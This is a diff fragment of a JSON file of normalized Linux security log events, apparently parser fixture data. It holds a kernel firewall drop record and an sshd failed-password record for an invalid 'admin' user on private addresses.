+      "vendor_name": "Linux",
+      "product_name": "kernel",
+      "product_event_type": "kernel_firewall",
+      "description": "<4>2026-12-13T08:07:03.000001+00:00 ip-10-0-2-30 kernel: fw-drop: IN=ens5 OUT=ens6 SRC=10.0.2.50 DST=10.0.3.9 LEN=40 PROTO=47"
+    },
+    "principal": {
+      "ip": [
+        "10.0.2.50"
+      ]
+    },
+    "target": {
+      "ip": [
+        "10.0.3.9"
+      ]
+    },
+    "observer": {
+      "hostname": "ip-10-0-2-30",
+      "application": "kernel"
+    },
+    "additional": {
+      "protocol": "47",
+      "in_interface": "ens5",
+      "out_interface": "ens6",
+      "log_prefix": "fw-drop:",
+      "syslog_facility": "kern",
+      "syslog_severity": "warning"
+    }
+  },
+  {
+    "metadata": {
+      "event_type": "USER_LOGIN",
+      "event_timestamp": "2026-12-13T08:08:00.000001Z",
+      "log_type": "NIX_SYSTEM",
+      "vendor_name": "Linux",
+      "product_name": "sshd",
+      "product_event_type": "sshd_failed_password",
+      "description": "<38>1 2026-12-13T08:08:00.000001+00:00 ip-10-0-2-30 sshd 845 - -  Failed password for invalid user admin from 10.0.2.50 port 40022 ssh2"
+    },
+    "principal": {
+      "ip": [
+        "10.0.2.50"
+      ],
+      "port": 40022
+    },
+    "target": {
+      "hostname": "ip-10-0-2-30",
+      "application": "sshd",
+      "process": {
+        "pid": "845"
+      },
+      "user": {
+        "userid": "admin"
+      }
+    },
+    "security_result": [
+      {
+        "action": [
+          "BLOCK"
+        ]
+      }
+    ],
+    "extensions": {
+      "auth": {
+        "type": "AUTHTYPE_UNSPECIFIED",
+        "mechanism": [
+          "USERNAME_PASSWORD"
+        ]
+      }
+    },
+    "additional": {
+      "auth_method": "password",
+      "invalid_user": "true",
+      "syslog_facility": "auth",
+      "syslog_severity": "info"
+    }
+  }
+]
